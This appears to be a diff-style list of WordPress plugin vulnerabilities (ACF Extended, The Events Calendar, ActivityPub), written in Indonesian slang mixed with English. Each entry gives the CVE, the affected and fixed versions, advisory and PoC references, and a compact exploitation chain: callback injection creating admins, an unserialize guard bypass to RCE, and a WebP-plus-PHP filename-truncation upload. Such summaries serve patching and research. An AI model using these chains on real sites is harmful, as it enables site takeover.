 - CVE-2025-13486 — ACF Extended 0.9.0.5 – 0.9.1.1: `acfe_module_form_front_render::prepare_form()` manggil `call_user_func_array($form['render'], array($form))` dari input `form[render]` di AJAX nopriv `acfe/form/render_form_ajax` → `wp_insert_user` bikin admin; fixed 0.9.2; Wordfence advisory (`wordfence.com/threat-intel/vulnerabilities/wordpress-plugins/acf-extended/...unauthenticated-remote-code-execution-in-prepare-form`), Metasploit `wp_acf_extended_rce.rb` (CERT.PL / Marcin Dudek)
 - CVE-2026-78006 — The Events Calendar ≤ 6.17.4: object injection di `is_safe_widget_instance()` (guard `@unserialize(..., allowed_classes=false)` + `contains_object()` bisa di-bypass pakai ekor invalid; `enable_rendering_widget_copied()` forge `wp_hash` integrity) → gadget `Lazy_Post_Collection::__unserialize()` → `custom_unserialize()` → `array_map(callback, ids)` = RCE; fixed 6.17.4.1; Wordfence Argus (Chloe Chamberland), blog `wordfence.com/blog/2026/09/wordfence-argus-identifies-two-critical-unauthenticated-vulnerability-chains-leading-to-remote-code-execution-in-the-events-calendar-plugin`
 - CVE-2026-78159 — The Events Calendar ≤ 6.17.3: code injection via widget `classes` map — `Element_Classes::parse_array()` manggil value string yang `is_callable()` (gak dibatasi Closure) → `wp_update_user` reset admin; fixed 6.17.3.1; delivery lewat komentar `wp:legacy-widget` + moderation preview (`do_blocks()` atas HTML komentar di template V2 single-event); PoC: `github.com/abraxas/CVE-2026-78159`, GHSA-9c57-9fxg-8x9j
+- CVE-2026-131965 — ActivityPub 8.0.0 – 9.4.3: remote media cache gak tervalidasi pas nge-render komentar — unauthenticated arbitrary file upload (CWE-434); fixed 9.4.4 (`OUTPUT_FORMATS` jpg/png + lookup cuma nama format output); PoC wpscan (vizz77, University of Turin; WPVDB `bceac166-f8df-4afb-8ddf-a5e372d51b44`): serve broken-but-valid WebP + PHP di ekor dgn `Content-Disposition: filename=<251 'a'>.php` → rename `.webp` 256 char gagal → `.php` nyangkut di `uploads/activitypub/emoji/<domain>/`; CVSS 9.8 (CISA-ADP), Wordfence 8.1
